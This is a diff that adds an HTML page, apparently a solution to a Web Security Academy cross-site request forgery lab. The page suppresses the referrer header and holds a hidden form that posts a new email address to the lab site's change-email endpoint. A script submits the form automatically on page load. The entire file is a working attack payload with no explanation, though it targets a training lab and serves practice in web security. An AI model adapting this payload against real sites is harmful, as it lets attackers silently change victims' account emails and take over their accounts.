@@ -1,0 +1,18 @@
+<html>
+
+<head>
+    <meta name="referrer" content="never">
+</head>
+
+<body>
+    <form action="https://0ad7009d048f2166841b31c100df0056.web-security-academy.net/my-account/change-email"
+        method="post" id="csrf-form">
+        <input type="hidden" name="email" value="test4@test.ca">
+    </form>
+
+    <script>
+        document.getElementById("csrf-form").submit();
+    </script>
+</body>
+
+</html>
